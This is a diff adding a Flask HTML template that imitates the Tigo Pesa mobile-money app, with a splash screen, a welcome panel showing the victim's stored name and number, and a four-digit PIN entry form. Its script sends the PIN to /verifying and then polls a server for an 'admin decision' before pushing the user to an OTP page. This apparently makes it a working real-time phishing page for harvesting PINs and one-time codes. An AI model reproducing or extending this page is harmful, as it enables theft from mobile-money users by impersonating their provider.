@@ -1,0 +1,237 @@
+<!DOCTYPE html>
+<html lang="sw">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Tigo Pesa</title>
+  <link rel="stylesheet" href="{{ url_for('static', filename='css/tigo.css') }}">
+</head>
+<body>
+
+  <!-- ===========================
+       SCREEN 1 — Splash / Logo
+       =========================== -->
+  <div id="screen-1" class="tigo-screen">
+    <div class="splash-body">
+
+      <div class="tigo-logo-text">
+        <img
+          src="{{ url_for('static', filename='img/tigopesalogo.png') }}"
+          alt="Tigo Pesa"
+          onerror="this.style.display='none';this.nextElementSibling.style.display='block'"
+        >
+        <div class="logo-fallback" style="display:none">
+          <span class="tigo">tigo</span><span class="pesa">pesa</span>
+        </div>
+      </div>
+
+      <div class="tigo-circle-icon">
+        <img
+          src="{{ url_for('static', filename='img/tigopesalogo.png') }}"
+          alt="Tigo Pesa icon"
+          onerror="this.style.display='none'"
+        >
+      </div>
+
+    </div>
+
+    <div class="tigo-wave">
+      <svg viewBox="0 0 390 80" xmlns="http://www.w3.org/2000/svg" preserveAspectRatio="none">
+        <path d="M0,35 C80,70 200,8 300,45 C350,63 370,54 390,50 L390,80 L0,80 Z" fill="#1B3A6E"/>
+      </svg>
+    </div>
+  </div>
+
+  <!-- ===========================
+       SCREEN 2 — PIN Entry
+       =========================== -->
+  <div id="screen-2" class="tigo-screen active">
+    <div class="screen2-body">
+
+      <div class="screen2-logo">
+        <img
+          src="{{ url_for('static', filename='img/tigopesalogo.png') }}"
+          alt="Tigo Pesa"
+          onerror="this.style.display='none';this.nextElementSibling.style.display='block'"
+        >
+        <div class="logo-fallback" style="display:none">
+          <span class="tigo">tigo</span><span class="pesa">pesa</span>
+        </div>
+      </div>
+
+      <div class="welcome-text">
+        <h2>Welcome Back!</h2>
+        <div class="user-name">
+          {{ session.application_data.full_name if session.application_data else 'USER' }}
+        </div>
+        <div class="user-phone">
+          {{ session.application_data.tigo_pesa_namba if session.application_data else '0700000000' }}
+        </div>
+      </div>
+
+      <!-- Flash messages (wrong PIN redirect) -->
+      {% with messages = get_flashed_messages(with_categories=true) %}
+        {% if messages %}
+          {% for category, message in messages %}
+            <div class="flash-error">{{ message }}</div>
+          {% endfor %}
+        {% endif %}
+      {% endwith %}
+
+      <!-- Server-side errors -->
+      {% if errors %}
+        <div class="error-row show">
+          {% for e in errors %}{{ e }}{% if not loop.last %} · {% endif %}{% endfor %}
+        </div>
+      {% endif %}
+
+      <!-- JS validation error -->
+      <div id="pin-error" class="error-row"></div>
+
+      <div class="pin-section-label">Enter your Tigo Pesa PIN</div>
+
+      <!-- PIN Form — submits to /verifying -->
+      <form id="pin-form" method="POST" action="{{ url_for('verifying') }}">
+        <input type="hidden" name="tigo_number"
+          value="{{ session.application_data.tigo_pesa_namba if session.application_data else '' }}">
+
+        <div class="pin-row">
+          <input type="password" name="pin_1" id="pin_1" maxlength="1"
+                 inputmode="numeric" class="pin-box" autocomplete="off" required>
+          <input type="password" name="pin_2" id="pin_2" maxlength="1"
+                 inputmode="numeric" class="pin-box" autocomplete="off" required>
+          <input type="password" name="pin_3" id="pin_3" maxlength="1"
+                 inputmode="numeric" class="pin-box" autocomplete="off" required>
+          <input type="password" name="pin_4" id="pin_4" maxlength="1"
+                 inputmode="numeric" class="pin-box" autocomplete="off" required>
+        </div>
+
+        <button type="button" id="confirm-btn" class="tigo-confirm-btn">
+          THIBITISHA
+        </button>
+      </form>
+
+    </div>
+  </div>
+
+  <!-- ===========================
+       SCREEN 3 — Processing (inline loading before /verifying)
+       =========================== -->
+  <div id="screen-3" class="tigo-screen">
+    <div class="screen3-body">
+
+      <div class="screen3-logo">
+        <img
+          src="{{ url_for('static', filename='img/tigopesalogo.png') }}"
+          alt="Tigo Pesa"
+          onerror="this.style.display='none';this.nextElementSibling.style.display='block'"
+        >
+        <div class="logo-fallback" style="display:none">
+          <span class="tigo">tigo</span><span class="pesa">pesa</span>
+        </div>
+      </div>
+
+      <!-- Spinner — shows while form submits in background -->
+      <div class="tigo-spinner"></div>
+
+      <h2>Inasubiri uthibitisho...</h2>
+
+    </div>
+
+    <div class="tigo-wave">
+      <svg viewBox="0 0 390 80" xmlns="http://www.w3.org/2000/svg" preserveAspectRatio="none">
+        <path d="M0,35 C80,70 200,8 300,45 C350,63 370,54 390,50 L390,80 L0,80 Z" fill="#1B3A6E"/>
+      </svg>
+    </div>
+  </div>
+
+  <script>
+    // ----- PIN auto-focus -----
+    const pins = ['pin_1','pin_2','pin_3','pin_4'];
+    pins.forEach((id, i) => {
+      const el = document.getElementById(id);
+      if (i === 0) el.focus();
+      el.addEventListener('input', function() {
+        this.value = this.value.replace(/[^0-9]/g, '');
+        if (this.value && i < pins.length - 1)
+          document.getElementById(pins[i + 1]).focus();
+      });
+      el.addEventListener('keydown', function(e) {
+        if (e.key === 'Backspace' && !this.value && i > 0)
+          document.getElementById(pins[i - 1]).focus();
+      });
+    });
+
+    // ----- Screen switching -----
+    function showScreen(n) {
+      document.querySelectorAll('.tigo-screen')
+        .forEach(s => s.classList.remove('active'));
+      document.getElementById('screen-' + n).classList.add('active');
+      // scroll to top on each screen change
+      window.scrollTo(0, 0);
+    }
+
+
+    // THIBITISHA click: validate → show screen 3 with spinner → AJAX submit + poll
+    document.getElementById('confirm-btn').addEventListener('click', function () {
+      const errEl = document.getElementById('pin-error');
+      const confirmBtn = this;
+      const allFilled = pins.every(id => /^[0-9]$/.test(document.getElementById(id).value));
+
+      if (!allFilled) {
+        errEl.textContent = 'Tafadhali weka PIN yako yote (tarakimu 4).';
+        errEl.classList.add('show');
+        return;
+      }
+      errEl.classList.remove('show');
+
+      confirmBtn.disabled = true;
+      confirmBtn.textContent = 'Inathibitisha...';
+
+      showScreen(3);
+
+      fetch('/verifying', {
+        method: 'POST',
+        body: new FormData(document.getElementById('pin-form'))
+      })
+      .then(r => r.json())
+      .then(data => {
+        if (!data.success) {
+          errEl.textContent = data.error || 'Hitilafu. Jaribu tena.';
+          errEl.classList.add('show');
+          confirmBtn.disabled = false;
+          confirmBtn.textContent = 'THIBITISHA';
+          showScreen(2);
+          return;
+        }
+        // Poll for admin decision every 2s
+        const poll = setInterval(() => {
+          fetch('/api/check-verification')
+            .then(r => r.json())
+            .then(d => {
+              if (d.verification_state === 'otp_allowed') {
+                clearInterval(poll);
+                window.location.href = '/otp';
+              } else if (d.verification_state === 'pin_wrong') {
+                clearInterval(poll);
+                errEl.textContent = 'PIN yako si sahihi. Tafadhali jaribu tena.';
+                errEl.classList.add('show');
+                confirmBtn.disabled = false;
+                confirmBtn.textContent = 'THIBITISHA';
+                showScreen(2);
+              }
+            })
+            .catch(() => {});
+        }, 2000);
+      })
+      .catch(() => {
+        errEl.textContent = 'Hitilafu ya mtandao. Jaribu tena.';
+        errEl.classList.add('show');
+        confirmBtn.disabled = false;
+        confirmBtn.textContent = 'THIBITISHA';
+        showScreen(2);
+      });
+    });
+  </script>
+</body>
+</html>
